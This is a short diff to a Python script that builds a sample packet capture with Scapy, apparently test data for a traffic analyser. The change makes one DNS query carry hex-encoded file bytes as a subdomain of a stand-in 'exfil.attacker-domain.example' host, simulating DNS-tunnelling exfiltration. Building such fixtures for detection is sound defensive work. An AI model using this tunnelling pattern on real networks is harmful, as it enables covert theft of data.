@@ -15,7 +15,7 @@ def create_sample_pcap(output_path: str = "samples/sample_traffic.pcap"):
     packets.append(
         Ether() / IP(src="192.168.1.15", dst="192.168.1.50") / TCP(sport=52311, dport=80, flags="PA") / Raw(load=http_payload)
     )
-    tunnel_domain = "https://attacker-domain.com"
+    tunnel_domain = "4d5a90000300000004000000ffff0000b8000000.exfil.attacker-domain.example"
     packets.append(
         Ether() / IP(src="192.168.1.18", dst="8.8.8.8") / UDP(sport=55123, dport=53) / DNS(rd=1, qd=DNSQR(qname=tunnel_domain))
     )
